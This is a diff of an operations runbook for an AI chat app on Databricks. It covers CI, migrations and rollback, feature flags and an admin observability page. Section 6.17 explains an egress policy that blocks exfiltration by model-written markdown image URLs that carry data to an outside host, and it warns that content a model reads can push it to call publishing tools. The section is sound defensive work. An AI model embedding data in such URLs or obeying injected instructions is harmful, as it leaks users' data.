@@ -22,7 +22,7 @@ profile of the target workspace; nothing here depends on a fixed host.
 
 | Response | Body | When |
 |---|---|---|
-| `200` | `{"status":"ok","db":"ok","version":"1.4.0","commit":null,"uptime_s":123}` | `SELECT 1` on Lakebase answered within 2 s |
+| `200` | `{"status":"ok","db":"ok","version":"2.0.0","commit":null,"uptime_s":123}` | `SELECT 1` on Lakebase answered within 2 s |
 | `503` | `{"status":"degraded"}` | The query failed or did not answer within 2 s; the reason is in the log (`health: database check failed: …`) |
 
 ```bash
@@ -328,6 +328,25 @@ models and latency. Those stay with the post-deploy smoke against the App URL
 ([§6.1](#61-deploy)). To reproduce it locally, see "Local smoke" in
 [CONTRIBUTING.md](../CONTRIBUTING.md#local-smoke).
 
+### 5.4 Fast iteration loop: the CI run is the gate
+
+Workers run **focused tests locally** (the file or folder they touched, plus
+`npm run typecheck`); they do not run the full node suite or the full Playwright
+suite on their machine. **The gate is the CI run on the exact PR head.** CI runs on pull
+requests to `main` and to the `megabrain/ui-revamp` integration branch; a new push
+cancels the previous run.
+
+| Job | What it does |
+| --- | --- |
+| `Unit tests (G-unit, G-iso) i/4` | the node suite split in 4 shards (`node tests/run.mjs --shard i/4`: a deterministic partition by file size, every file in exactly one shard), each with its own Postgres service; `--fail-on-skip` and every `--expect` count are enforced in the shard that runs the file |
+| `Build & QA` | docs i18n, `npm run qa`, bundle, boot, smoke, report-only audit |
+| `E2E + accessibility (G-e2e) i/4` | Playwright split in 4 shards (`--shard=i/4`, whole files; the a11y regression bar stays in one shard) |
+| `Typecheck`, `Changelog`, `databricks bundle validate` | as before; the bundle job skips (does not fail) without workspace credentials |
+| `CI gate` | the single required check: green only when every job above succeeded (the changelog and bundle jobs may be skipped) |
+
+Reproduce one shard locally with `node tests/run.mjs --shard 2/4 ...` (it needs a
+Postgres and `PGPORT`, like the full run).
+
 ### CI (ephemeral Lakebase branch)
 
 The [`Lakebase branch`](../.github/workflows/lakebase-branch.yml) workflow (separate from
@@ -398,6 +417,9 @@ AI_PRISM_TARGET=prod ./deploy.sh <PROFILE>
 
 **Manual, step by step** (the same sequence the script runs; use it to resume a failed run).
 Feature PRs do not commit `client/dist` or `server-dist`; release PRs rebuild and commit them.
+
+The release gate runs `databricks bundle plan -o json` with Databricks CLI ≥ 1.20 (the only engine there is the
+direct one), not only `bundle validate`: validate does not plan, so it passes configurations that fail on deploy.
 
 <!-- i18n: code-translated en=19a229b432d5 -->
 ```bash
@@ -487,6 +509,8 @@ server/migrations/NNNN_<name>.down.sql   its rollback (required)
 
 The `schema_migrations(version, name, checksum, applied_at)` table records what has been
 applied. Version `0001_baseline` is exactly the schema 1.4 created at boot.
+
+**The numbering has intentional gaps.** The versions `0004`, `0013`, `0022` and `0023` do not exist (they were reserved and never shipped), so `0001`..`0030` is **26 migrations**, not 30. A count of 26 rows in `schema_migrations` after a fresh install is correct, not a failure.
 
 **At boot (automatic).** The first request of each process runs `ensureSchema`, which
 applies the pending migrations in order. Each one runs in a transaction together with its
@@ -597,6 +621,39 @@ seconds at current volume. If the ledger is large, deploy in a quiet window. Rol
 `node scripts/migrate.mjs down --to 0009`: it drops the policy and the index and touches no data.
 Only `server/db/adminUsage.ts` reads the ledger with the admin flag, and it returns aggregates.
 
+**`0030_live_sharing` (live sharing, server side).** It turns the dormant live policies of 0027 into a working feature. It adds `aip_sharing_max_rank()` (the admin's `sharing.maxRole`, read at every statement; a missing or invalid value reads as `manage`) and replaces three of 0027's functions (`aip_share_rank`, `aip_my_live_session_ids`, `aip_my_live_artifact_ids`) so every rank they compute is capped by it; adds two UPDATE policies named `aips_live_post_update` (on `chat_sessions` for a live rank of 2, and on `chat_messages` for a live rank of 2 on the rows the caller sent: every turn writes `variant_group`, `updated_at` and `chart_candidates` through them); and replaces `aipj_session_guard` with the column allowlist per rank (edit: `updated_at`, `chart_candidates`; manage adds `title`, `system_prompt`, `model`, `enabled_tools`; only the creator changes `user_email`, `project_id`, `ephemeral`, `embedding`) and a backstop that a chat with a valid live share cannot be moved into a project. Live stays **off** until an admin sets `sharing.live` to `on`. Its `down` drops the two policies by exact name, restores 0027's function bodies and guard, drops `aip_sharing_max_rank()`, and deletes no data; after it a live editor's turn no longer commits, so turn live off first (`sharing.live: off`). **Residual:** the per-chat turn lock (`server/turnLock.ts`) is in-process: with more than one app instance two people can start a turn on the same chat at once; both commit, in order, and nothing is lost.
+
+**`0029_share_owner_admin` (snapshot sharing UX).** The creator of a chat can now see and revoke a snapshot of it that a project manager made (`aips_source_owner_read`, `aips_source_owner_revoke`; she changes nothing else, and `aips_share_guard` now lets only the share's own creator change its expiry). The admin sharing card reads and revokes shares through two SECURITY DEFINER functions, `aip_admin_list_shares` (metadata only: no title, no token, no snapshot) and `aip_admin_revoke_share` (writes `revoked_at` only), both gated on the admin flag of the transaction (`app.is_admin`, set only behind the app's admin check); there is deliberately **no admin policy on `shares`**, because a policy cannot hide the snapshot column. `aipa_share_audit_insert` is replaced with one added branch: the chat's creator may audit her own `share.revoke` of a manager's snapshot, and no other `share.*` action for it (every other action keeps the 0027 predicate, so she cannot forge a `share.create` or `share.view` for someone else's share). DDL only, no data. Its `down` drops the two policies and the two functions by exact name and restores the guard and the audit policy to their 0027 bodies: after it the chat's creator no longer sees a manager's snapshot and the admin card has nothing to call. Rollback: `node scripts/migrate.mjs down --to 28`.
+
+**`0027_shares` (shares core and snapshot).** It creates `shares` and `share_recipients`, six `aip_*` functions, the `aips_*` policies, four triggers, and one INSERT policy on `admin_audit` (`aipa_share_audit_insert`), and replaces the body of `aipj_session_guard`. The artifact delete gate (`aips_session_owner_delete`, `aips_owner_delete_gate`) belongs to `0026_artifact_audit` and is not touched. Its `down` drops all of that (by the exact names it created), **deletes every share and every snapshot** (and with them every live grant, once live mode exists) and restores `aipj_session_guard` to its 0005 body; the `share.*` rows already in `admin_audit` stay. Recipients' own copies ("Fazer minha cópia") stay, because they are ordinary chats. Nothing else needs doing before it: `migrate.mjs down --to 26` reverts only it; 0026's policies and trigger stay.
+
+**`0026_artifact_audit` (Artifacts tab).** The owner of an artifact is the creator of its source chat, whoever authored it. It adds `aips_session_owner_delete` (a permissive DELETE policy on the four artifact tables, so the chat creator can delete another member's artifact) and `aips_owner_delete_gate` (its RESTRICTIVE twin: only the chat creator deletes, even with app-role SQL; the chat's own delete cascades regardless), an `AFTER DELETE` trigger (`aipa_artifact_deleted`, SECURITY DEFINER, pinned search_path) that writes the `artifact.delete` row of `admin_audit` for a delete that really happened, in the same transaction (target `artifact:<kind>:<id>`, no details), and the `aipa_artifact_audit_insert` policy that admits that row only from inside the trigger, so the app role cannot append one itself. The audit actor is always derived from `app.user_email` with the unkeyed hash; nothing the caller sets reaches it (the keyed `h2:` form of other audit rows is not used for this event). DDL only, no data, no lock beyond the policies and triggers. Rollback is `node scripts/migrate.mjs down --to <previous version>`: it drops the trigger, the function and the policies, the gate included (after that only the author can delete an artifact again) and keeps the `artifact.delete` rows already written (the table is append-only).
+
+**`0020_sharing_hardening` (project hardening, D84).** It keys `chat_genie_conversations` by (session, space, user), adds the
+seed columns and the Artifacts-tab indexes (plain `CREATE INDEX`: they build in seconds and briefly block writes to those four
+tables), and one INSERT policy on `admin_audit` (`aipa_project_audit_insert`) so a member can append the `project.*` rows of their
+own mutation. The old primary key `(session_id, space_id)` cannot hold the rows of several users for one space (the table has no
+primary key after 0020, only the expression unique index; do not add one), so the 0020 `down` refuses while such rows exist.
+
+The rollback target is 19 and it reverts **every** applied migration above 19, newest first, each in its own transaction: it does
+not stop at 0020. Today that is `0030_live_sharing`, `0029_share_owner_admin`, `0028_uc_skill_prefs` (it drops every user's UC skill modes and the record of which UC skill steered each answer), `0027_shares`, `0026_artifact_audit`, `0024_ds_owner_edits_global`, `0021_artifact_concurrency` and `0020_sharing_hardening`; in 2.0.0 it
+also includes any later one. `0019_model_removed` and everything below stay. The newer migrations are reverted **before** the runner
+reaches 0020, so if 0020 then refuses they are already gone: check the precondition first and start the rollback only when it holds.
+
+1. Check, read-only, as the identity that runs `migrate.mjs` (the 0020 `down` runs the same check):
+
+   ```sql
+   SELECT session_id, space_id, count(*) AS conversations
+     FROM ai_prism.chat_genie_conversations
+    GROUP BY session_id, space_id
+   HAVING count(*) > 1;
+   ```
+
+   No rows: go to step 3. Rows: do step 2 first.
+2. As the owner, off-hours: `node scripts/migrate.mjs dedupe-genie-conversations`. It keeps one row per (chat, space), the chat creator's first, then the most recently updated; it prints counts only and is idempotent (when unsure, run it again). It takes an `ACCESS EXCLUSIVE` lock on `chat_genie_conversations` and `chat_sessions` until it commits. The rows it removes are only Genie thread ids: the next turn of that user starts a new Genie conversation.
+3. `node scripts/migrate.mjs down --to 19 --yes`. The `project.*` rows already written to `admin_audit` stay (the table is append-only).
+4. Recovery, only if step 3 still stops at 0020 (a second user wrote a Genie conversation after the check): the migrations newer than 0020 are already reverted, and with `0024_ds_owner_edits_global` gone the design-system scope guard it installed is gone too. Do not leave the database like that: run `node scripts/migrate.mjs up`, which re-applies them (0020 is still applied), then repeat from step 1.
+
 ### 6.5 Tokens and Lakebase
 
 | Symptom (log or response) | Likely cause | Action |
@@ -698,8 +755,12 @@ migration 0007):
 - `orgInstructions`: up to 8,000 characters, added to every turn as one system message.
   An empty value removes it. Other app instances pick up a change within a minute.
 
-**The sweep** (`server/retention.ts`) checks every hour, starting 5 minutes after boot, and
-runs at most once a day across every instance. It runs inside a `pg_try_advisory_xact_lock`:
+**The sweep** (`server/retention.ts`) has no timer, so an idle app never wakes its database:
+the first signed-in request after an hour starts the maintenance round in the background
+(`server/maintenance.ts`; the retention, temporary-chat, share and turn sweeps), never in that
+request's path, and one stored stamp plus an advisory lock make N instances start one round. The
+retention sweep itself runs at most once a day across every instance. `RETENTION_SWEEP=off` turns
+the round off. It runs inside a `pg_try_advisory_xact_lock`:
 if a second instance tries while one runs, it skips and logs `retention sweep: skipped
 (locked)`. Each run logs one line with its counts, for example
 `retention sweep: done sessions=12 users=3 images=4 files_deleted=4 files_failed=0
@@ -1021,6 +1082,169 @@ credential"). Seen live; the grant fixed it.
 "ships off because the gateway does not forward" outcome nor the dedicated sandbox origin is needed. The feature still ships
 off by default, as designed. What this check did not cover: capturing a View in a real chat turn (it needs a service whose
 credential is per user or the caller's own Databricks identity) and the View running its bridge inside a real conversation.
+
+---
+
+### 6.17 Egress CSP (2.0.0): allow an origin, emergency switch, reading the logs
+
+From 2.0.0 the browser loads images, fonts, stylesheets, media, fetches and frames only from the app itself (plus `data:` and `blob:`). Text that a model or a tool writes into an answer, a document or a deck (`![x](https://host/p.png?d=<data>)`) can no longer make the browser call an outside host with no click. Versions before 2.0.0 do not have this protection: the answer to "are we exposed" is **upgrade to 2.0.0**.
+
+**Allow an origin (a design system that really uses a remote font or image).**
+- **Admin card, no redeploy:** Settings > Administrators > *External asset origins*. Add an `https://host[:port]` origin (no wildcard, path, IP address, or Databricks host), then save. The change reaches every replica within about 15 s and applies to pages loaded after that. Each change is recorded in the admin audit trail (`egress.settings`).
+- **`app.yaml`, for infrastructure as code:** `EXTERNAL_ASSET_ORIGINS` (space- or comma-separated origins). It is a floor: the card adds to it and cannot remove it. An invalid entry is dropped, never emitted.
+- An allowed origin opens **only** `img-src`, `font-src` and `style-src`. It never opens `connect-src`, `media-src`, `frame-src`, `default-src` or `script-src`. Anything an allowed origin receives in a URL is readable by whoever runs it, so add only hosts your organization controls, never shared hosting, form or script services. A design system that needs a script library must vendor it in the zip.
+
+**Emergency switch.** `CSP_EGRESS=report` in the `env` of `app.yaml`, then redeploy **the same build** (no rebuild; the bundle's `config.env` does not reach the app). The value must be exactly `report`: any other value (`Report`, `report `, a typo) keeps enforcement and writes one warning at boot. It removes only the browser part: the egress and script directives leave the enforced header, and the Report-Only policy keeps watching. It does **not** turn off the other layers, which stay on: the placeholder for external images in the chat and documents, the deck sanitizer (on save and on read), the `web_fetch` URL rule, and the system-prompt rule. Use it for a short time, fix the cause (usually an origin to allow), and remove it.
+
+**Reading the logs** (`databricks apps logs <app> -p <PROFILE>`; every line is one JSON object, see [§2](#2-logs)):
+
+```bash
+# a browser blocked a load (enforce) or would have (report): directive and origin only, never a path or a query
+grep -o '{"ts".*}' app.log | jq -r 'select(.msg | startswith("csp report:")) | .msg | sub("^csp report: "; "") | fromjson | [.disposition, .directive, .blocked, (.document // "")] | @tsv' | sort | uniq -c | sort -rn
+
+# the server removed or refused an external reference: surface, kind and host only
+grep -o '{"ts".*}' app.log | jq -r 'select(.msg | contains("egress_blocked")) | .msg | fromjson | [.surface, .kind, (.hosts | join(","))] | @tsv' | sort | uniq -c | sort -rn
+```
+
+- `csp_violation` (`csp report: {...}`): `directive` (`img-src`, `font-src`, `style-src`, `script-src`...), `blocked` (the origin, or `inline`, `eval`, `data`, `blob`; clipped to 120 characters, so a very long origin can be cut, without a marker), optional `document` (`about:srcdoc` for a frame), `disposition` (`enforce` or `report`). A rate limit per user (`CSP_REPORT_PER_MIN`, default 60) applies. A recurring `blocked` origin from a design system is the signal to allow it; a host you do not recognize that shows up right after a model turn is the attempt this release stops.
+- `egress_blocked`: `surface` (`answer`, `deck`, `document`, `web_fetch`), `kind` (`image`, `link`, `css`, `handler`, `url`), `hosts` (hostnames only), `count`, `route`, and `truncated` when a size cap was hit. A rate limit per user (`EGRESS_LOG_PER_MIN`, default 60; `0` = unlimited) applies. `request_id` and `user_hash` come from the request, so a line can be tied to the turn without carrying the content.
+
+**Tool arguments (what the browser rule cannot cover).** The CSP protects the browser. A tool runs on the server and can send what the model gives it:
+- Keep the serverless **network policy** of the workspace restrictive, so the Python tool (UC function) has no outbound network. The app cannot check this for you.
+- Review which **external MCP tools** can write or publish (post a message, create a ticket, send an email, upload a file), and disable the ones that are not needed (the MCP connections and the tool policy in Settings). Content the model read can ask it to call them.
+- **Web search** sends the query to the provider the admin chose ([web-search.md](web-search.md)). `web_fetch` only opens a URL that a user typed or that a `web_search`/`web_fetch` result listed; other tool results (Genie, MCP, files) do not count.
+
+**Known residual.** Inline script in a sandboxed frame (design-system cards, slides) can still open a WebRTC connection (a STUN packet reached a loopback listener in a Chromium probe). Navigating the frame to an outside host is blocked by `frame-src`. Closing WebRTC needs those frames on their own origin and policy (planned for 2.x).
+
+### 6.18 Intent router (2.0.0): `INTENT_ROUTER` and the OpenJev endpoint
+
+The turn decides what it is about (deck, document, spreadsheet, image, company data) with a Haiku classifier on turns the regexes cannot read ([web-search.md](web-search.md) and the tool policy are not affected). The router can also ask OpenJev (Qwen3.5 4B on System One), a small decision model that answers yes/no questions in one batched request (about 0.3 s, about US$ 0.04 per 1,000 turns).
+
+| Variable | Values | Effect |
+|---|---|---|
+| `INTENT_ROUTER` | `race` (default), `shadow`, `haiku` | `race`: both start together; when OpenJev is confident its rules decide and the Haiku request is aborted, otherwise Haiku decides; if both fail the regexes decide. `shadow`: Haiku still decides; OpenJev runs in parallel, is never awaited, and only writes the `intent_router` telemetry event. `haiku`: the Haiku classifier alone, as before (the revert). Any other value is `haiku`. |
+| `INTENT_OPENJEV_ENDPOINT` | default `system.ai.openjev-qwen35-4b` | The System One model used by `shadow` and `race`. An empty value turns OpenJev off. If the workspace does not have the endpoint (HTTP 404), the router logs one `intent router: OpenJev endpoint not found` line, uses Haiku, and tries again after 10 minutes. |
+
+`race` is the default, so a fresh install works with no setting (offline re-score on 40 held-out items: race 40/40, equal to Haiku, deck recall on multi-route requests 7/7). To revert, set `INTENT_ROUTER=haiku` in the `env` of `app.yaml` (the commented line is there) and redeploy the same build; there is no migration, and that is the whole rollback.
+
+- **Failures are logged:** an OpenJev HTTP error, timeout, network error or unreadable reply writes one `intent router: OpenJev <kind>; the Haiku classifier decides this turn` warning per kind every 10 minutes (never the message), and the turn goes on with Haiku.
+- **What it never does:** remove an enabled tool or web search. The OpenJev verdict on tools and web is a hint written to telemetry, nothing else.
+- **Ledger:** each OpenJev call is one `intent_openjev` row (input US$ 0.042 per 1M tokens, output 0). The model is not a chat model and never appears in the picker. The call does not carry `usage_context`, so it is not in the cost dashboard's per-app scope.
+- **Telemetry:** one `intent_router` span per classified turn with `mode`, `gate`, `regex`, `haiku`, `openjev_probs`, `resolved`, `confident`, `chosen_source` (`openjev`, `haiku` or `regex`), `ms_openjev`, `ms_haiku`, `haiku_empty`. It carries probabilities and decisions only, never the message text.
+- **Before `race` is the default:** compare `resolved` with `haiku` in shadow (agreement on the artifact policies, share of `confident` turns, p95 of `ms_openjev`).
+
+### 6.19 Image generation: kill switch and the enabled set
+
+The image model of a turn is always one the admin has enabled (Settings → models): the client's choice, else the user's saved one, else the org default (`databricks-gemini-3-1-flash-image`), else the first enabled; a disabled id is never sent to the gateway. When the client names an image model that is no longer enabled (a stale picker), the turn does not fail: it uses the fallback above and adds a short line to the answer (`The image model X is no longer available; I used Y.`, also sent as a `notice` event; X is shown only when the requested id is a model of the catalog, otherwise the line says "the requested image model", so text from the request never reaches the saved answer; a non-text or oversized `imageModel` is ignored) on chat, continue and regenerate. If the admin disables every image model, image generation is off (no curated fallback); a failed read of the catalog also offers no image model for that turn. `PUT /api/image-models/selected` answers 400 for an id outside the enabled set.
+
+`IMAGE_GENERATION=off` (exact literal, in the `env` of `app.yaml`, then redeploy: it is read per request) turns image generation off: the `generate_image` tool is not offered and `GET /api/image-models` returns an empty list. Any other value, or unset, leaves it on.
+
+### 6.20 Full Genie result export: `GENIE_FULL_EXPORT` and the P1b check
+
+"Download the full result (CSV)" of a Genie One answer re-runs the SQL Genie ran, as the person who clicks, and streams the whole result (Genie itself only hands the app 50 sample rows). It ships **off**: neither `app.yaml` nor the bundle sets it, so a new deploy does not offer it until an operator decides to.
+
+`GENIE_FULL_EXPORT=on` (exact literal `on`, trimmed, any case, in the `env` of `app.yaml`, then redeploy: it is read per request) turns it on. Unset, empty, `off` or any other value leaves it off: the four export routes answer 404 as if they did not exist, and the messages payload carries no `exportRefs`, so the client has nothing to show. It needs the user to have CAN USE on the warehouse `SQL_WAREHOUSE_ID` and SELECT on the tables of the query; `GENIE_EXPORT_MAX_BYTES` can only lower the 1 GiB ceiling.
+
+The statement runs with the user's token exchanged for the read-only scope `sql:restricted-query` at `/oidc/v1/token`. The exchange was measured with a user OAuth token, **not** with the on-behalf-of token of a deployed app, so check it once on the real deploy (P1b) before leaving the feature on:
+
+1. Deploy with `GENIE_FULL_EXPORT=on`, ask Genie One a question that returns a table, and start an export (`POST /api/sessions/:id/messages/:messageId/tool-calls/:callId/full-export`).
+2. Read the answer and the log:
+
+| Result | Meaning | Action |
+|---|---|---|
+| `202`, then the status becomes `ready` and the file downloads | The workspace accepts the app's on-behalf-of token for `sql:restricted-query`. | Leave it on. |
+| `503` `readonly_unavailable`, and the log line `genie_readonly_exchange_failed` with the HTTP status and the OAuth error code | The exchange is refused. No statement was sent (there is never a fallback to the user's own token). | Set `GENIE_FULL_EXPORT` back to `off` and redeploy; "Abrir na Genie" stays. Report the status and the OAuth error code. |
+| `409` `not_exportable` | The answer has nothing to export (Genie's statement did not succeed, or it is not a single query), or Databricks refused the statement in its read-only session. | None: expected for that answer. |
+
+The log line carries only the reason, the HTTP status and the OAuth error code, never a token. To turn the export off at any time, remove the variable or set it to `off`, and redeploy.
+
+### 6.21 Slide render host: `DECK_VISUAL_REVIEW` and the headless browser
+
+The deck review (2.0.0) measures each slide in a real browser on the server, so it reads the same layout the user sees. The render host (`server/slideRender/`) owns that browser. It ships **on**: `app.yaml` sets `DECK_VISUAL_REVIEW` to `full`, so a deployed app reviews every generated deck. An administrator turns it off by setting the value to `off` in the `env` of `app.yaml` (or to `check` for the geometry and contrast checks only, with no vision pass) and redeploying; with `off` nothing launches and nothing is downloaded at run time. The default comes from `app.yaml`: the server code itself treats an unset variable as `off`, so a local dev server, or a deploy whose `app.yaml` has no such entry, runs without review.
+
+`DECK_VISUAL_REVIEW` takes `off` (what the server does when it is unset; any other value also means off), `check` (geometry and contrast checks only) or `full` (checks plus one vision pass per slide; the `app.yaml` default). Change it in `app.yaml` and redeploy. With it on, each generated slide is rendered and checked as soon as it is complete, fixed by the deck's own model when the checker finds something (a fix is kept only if the score strictly improves, never drops or invents a number, and never touches a design-system image), and looked at once by the fast vision model (`full`). The deck is never blocked: what cannot be fixed is delivered and reported. The review's model calls are ledgered as kind `deck_review` and count toward budgets.
+
+Every bound has a default and a ceiling, and is set in `env` like the mode: `DECK_REVIEW_LINT_FIXES` (2 per slide, max 4), `DECK_REVIEW_VISION_FIXES` (1 per slide, max 2), `DECK_REVIEW_FIX_CALLS` (24 fix calls per deck, max 100), `DECK_REVIEW_TAIL_MS` (90000: how long the review may run after the last slide is generated, max 600000) and `DECK_REVIEW_MAX_TOKENS` (400000 tokens of review calls per deck, max 5000000). A value that is not a positive integer is ignored. The bounds are enforced before every call: a model call reserves its tokens (a conservative estimate of its input, with a 25% margin, plus a capped output) before it starts, the request carries that output cap as `max_tokens`, concurrent slides can never admit more than is left, a call whose estimated input plus least useful output no longer fits is refused, and the tail deadline aborts the calls still in flight. The real usage is always recorded when the gateway returns it (never clamped), and a reply with missing or partial usage is charged its whole reservation. A provider counts the input itself, so the token cap is not absolute: the only way past it is an input estimate that was too low. The overshoot is at most the sum of the input-estimate errors of the calls in flight at that moment (up to 4 slide workers at once), and once the cap is reached no further call is admitted. A review with any finding left, or any slide not checked, is recorded as `incomplete` on the version.
+
+**Cost and known limits of the default (2.0.0).** Measured on 60 generated decks (10 prompts, 2 design systems, 3 runs, `databricks-claude-sonnet-5-5`): a deck costs about US$ 0.29 with the review against about US$ 0.15 without it, and the `deck_review` calls are about half of that. Tokens per deck rise by 66% (control design system) to 96% (reference design system). The review lowers text overflow to zero in 97% to 100% of decks, but it does **not** reach its other targets: contrast findings reach zero in only 13% (reference) and 50% (control) of decks, against a 95% target; the first visible element still takes about 14 s, which is model latency before the first slide token, not the review; and a light logo placed on a light background is not detected by any rule. Most decks therefore finish the review as `incomplete` (a finding is left and reported, never hidden). If that cost is not wanted, set `off`.
+
+What the host does, and the limits to know:
+
+- **Lazy and bounded.** The browser starts on the first render, never at boot. At most 2 pages render at once, 16 more wait, and the 19th job is refused at once (the slide is reported as not reviewed, the deck is delivered). A job has 10 s. The browser closes after 5 min idle.
+- **Offline.** Each job runs in a fresh context: every request is aborted, service workers are blocked, and the document carries a policy (`default-src 'none'`) that stops page scripts and handlers. Fonts and images must be embedded (`data:`) to count.
+- **No secrets in the browser.** The child process gets only `PATH`, `HOME`, `TMPDIR`, `LANG`, `LD_LIBRARY_PATH` and the font path: no token, no `DATABRICKS_*`, no `PG*`. The Chromium sandbox stays on.
+- **Crashes.** A crashed browser is relaunched after a backoff (250 ms, doubling, up to 5 s). Three crashes or failed launches within 5 min open a breaker: rendering is off for 10 min, then it tries again.
+- **Unavailable is not an error.** If the browser cannot start, `available()` is false and the review reports `renderer_unavailable`; the deck is still delivered.
+
+On Databricks Apps (x86_64, no system browser) the host uses `@sparticuz/chromium` (about 60 MB installed from npm, about 190 MB unpacked into `/tmp` on first use). Spike S0 measured the real sandbox working (user namespaces are available), about 110 ms per slide and 230 MB (PSS) for 2 pages. The host sets `AWS_EXECUTION_ENV` itself before loading the package, which makes it unpack the system libraries Apps lacks, and wipes a stale `/tmp/{chromium,al2023,fonts}` left by an earlier start without them. `/tmp` is small, so the host runs with `--disable-dev-shm-usage` and never writes screenshots to disk. Anywhere else it uses Playwright's Chromium, else the installed Google Chrome. `SLIDE_RENDER_BROWSER` (`sparticuz`, `playwright` or `chrome`) forces one.
+
+If the first render on a new deploy answers `renderer_unavailable`, read the log line `slide_render_unavailable` (the cause, never slide text). The usual causes are a missing library (the unpack did not run) or a platform without user namespaces; there is no switch that turns the sandbox off in production.
+
+### 6.22 Observability Center (2.0.0): what admins see and do
+
+The Observability Center is an admin page that shows what is happening on the platform without showing what people wrote.
+It has four tabs: **Activity**, **Shares**, **Agent approvals** and **Audit**.
+
+**Who can open it and how.** Only administrators. The sidebar has an **Observability** entry for admins (in the collapsed rail it
+is an icon with the same name); a non-admin has no entry. The page lives at `#/observability` and each tab at
+`#/observability/<tab>` (`activity`, `shares`, `agentApprovals`, `audit`). A non-admin who opens the link by hand sees the
+**Admins only** panel and nothing else: the server answers `403` to `GET /api/admin/observability/meta` and the page makes no other
+request. An unknown or hidden tab in the URL lands on the first visible tab.
+
+**Metadata only.** Admins see counts, kinds, e-mails and dates, never the title or content of a chat or an artifact. The page
+says so under its title. For Activity, Shares and Audit the database enforces it: those reads go through fixed-column
+`SECURITY DEFINER` functions that return no content column. One deliberate exception: to decide on an agent share request, the
+admin sees the **definition** of the exact agent version being approved (its graph and settings), so they approve what they read.
+That is the agent's definition only: never a run, a chat, an output or an artifact.
+
+| Tab | What it shows | Source |
+|---|---|---|
+| **Activity** | Totals for a period (active users, chats, turns, artifacts created and edited, images, tool calls and errors, model calls, tokens, estimated cost, calls without a price), turns per day, a top-100 users table (by cost, then turns), and breakdowns by kind, model, tool and artifact kind. The period is 7, 30 (the default) or 90 days, or a custom range of at most 90 days that ends today or earlier. | `GET /api/admin/observability/activity?from=&to=` |
+| **Shares** | Every share on the platform: owner, recipients, item kind, versions, access, expiry, creation, status and last viewed. Filter by status (`active` by default, `expired`, `revoked`, `all`) and by the owner's full e-mail. No title, token or snapshot is returned. | `GET /api/admin/shares?status=&owner=&limit=&cursor=` |
+| **Agent approvals** | The queue of Studio agents whose owner asked to share them workspace-wide or account-wide: approve, reject or revoke. | `GET /api/admin/agent-share-requests` and the decisions below it |
+| **Audit** | The admin audit trail, newest first, filtered by an action prefix (for example `share.`) and an actor hash. | `GET /api/admin/audit` (§6.8) |
+
+- **Drill-down is audited.** In Activity, opening one user from the users table reads `activity?user=<exact e-mail>`. The server writes
+  an `observability.user_view` row (the user as a keyed hash, never the e-mail, plus the period) **before** it reads the data. If the
+  audit write fails, the request fails and returns no data. The page says "This view is recorded in the audit log."
+- **Revoke a share.** In Shares an admin revokes an active share with `POST /api/admin/shares/:id/revoke`. A **reason of 1 to 500
+  characters** (after trimming) is required: an empty reason answers `400 reason_required`, a longer one `400 reason_too_long`. The
+  revoke, the owner's notification and the `share.revoke` audit row (`{ by: 'admin', reason }`) commit in one transaction, so none of
+  them exists without the others. A share that is unknown, expired or already revoked answers `404 share_not_found`. The owner
+  sees "An administrator revoked a share of yours." in the notifications bell (nothing is sent when the admin revokes their own share).
+- **Reject or revoke an agent share.** In Agent approvals, rejecting a request and revoking an approved share also need a reason of
+  1 to 500 characters. Each decision writes its `agent.share.*` audit row and the owner's bell notification together. Approving needs
+  the hash the admin reviewed (`409 hash_mismatch` if the agent changed), and an admin cannot decide their own request (`403 own_request`).
+- **Pending badge.** The number of requests waiting for a decision shows on the **Agent approvals** tab and on the sidebar entry
+  (it shows from 1 and reads `99+` above 99). It comes from `pendingAgentRequests` in `GET /api/admin/observability/meta` and refreshes
+  on every route change and after each decision.
+- **When agents are off.** The Agent approvals tab is hidden, and no badge shows, if `agent_studio_enabled` or
+  `agent_broad_share_enabled` is explicitly `false` in the app settings, or if the agent tables do not exist. The other tabs are
+  unaffected, and `meta` reports `agentApprovals: false` with `pendingAgentRequests: null`.
+- **Errors.** A period that is invalid or longer than 90 days answers `400 bad_period`, a malformed e-mail `400 invalid_user`, and a
+  query that exceeds the database's 10 s limit `503 activity_timeout` (the page asks for a shorter period). Every answer of the
+  `observability` and `shares` routes is `Cache-Control: private, no-store`: successes, route errors and the admin refusals (401, 403,
+  404). The app's global CSRF refusal (403) and malformed-JSON refusal (400) happen before these routes and carry no data, so they have
+  nothing to cache.
+
+**The hardening of the admin reads (migration 0046, "O1").** Before 2.0.0 two row-level security policies let the admin flag alone read
+all of `admin_audit` (0007) and `usage_ledger` (0010). That flag is a per-transaction setting the app writes itself, so a forged flag
+could read every row. Both policies are gone. The admin reads now use four `SECURITY DEFINER` functions
+(`aip_admin_list_audit`, `aip_admin_audit_count`, `aip_admin_bootstrap_seen`, `aip_admin_ledger_rollup`) over one policy,
+`aipo_definer_read`, that matches only inside those functions. Each function needs the flag, and every one but the boot check also needs
+a user identity, otherwise it returns nothing; none returns a content column. The migration is idempotent and has a `down`; roll the
+code back before running `down`, because the previous release reads the raw tables (§6.4).
+
+**Schedules are not in the center.** There is no Schedules tab in 2.0.0. The slot exists in the code but is hidden by a build flag, and
+a link to `#/observability/schedules` lands on the first visible tab. A view of every schedule with average cost per run, frequency, the
+last access date and an admin **pause** is **not shipped**: it comes in 2.x. Today schedules are managed in other places:
+
+- Owners manage their own scheduled agents at `#/schedules` (**Scheduled agents** in the sidebar and the Agents tab), where they enable
+  or disable a schedule and read the run history (see [agents.md](agents.md#scheduled-agents)).
+- Admins approve, reject or revoke a scheduled agent, and set the cost cap, with `GET /api/admin/agents`, its `approve`, `reject` and
+  `revoke` routes and `PUT /api/admin/agents/settings` (§6.15).
+
+Of what the request asked for, shares are the part the center both lists and acts on today: an admin can cancel a share there.
 
 ---
 
